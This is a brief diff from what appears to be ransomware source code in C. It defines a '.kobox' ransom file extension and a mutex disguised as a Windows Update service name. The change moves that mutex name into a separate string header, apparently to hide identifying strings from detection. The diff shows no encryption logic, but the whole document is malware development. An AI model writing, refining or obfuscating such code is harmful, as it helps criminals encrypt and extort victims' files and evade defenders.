@@ -17,6 +17,7 @@
 #include "debug.h"
 #include "args.h"
 #include "identity.h"
+#include "strblob.h"
 
 #pragma comment(lib, "iphlpapi.lib")
 #pragma comment(lib, "netapi32.lib")
@@ -126,7 +127,7 @@ static BOOL debug_mode = 0;
 
 static HCRYPTPROV hProv = 0;
 
-#define VERSION_MUTEX "WUService_2f91ad"
+#define VERSION_MUTEX ID_MUTEX
 
 #define RANSOM_EXT L".kobox"
 #define RANSOM_EXT_LEN (sizeof(RANSOM_EXT)/sizeof(WCHAR) - 1)
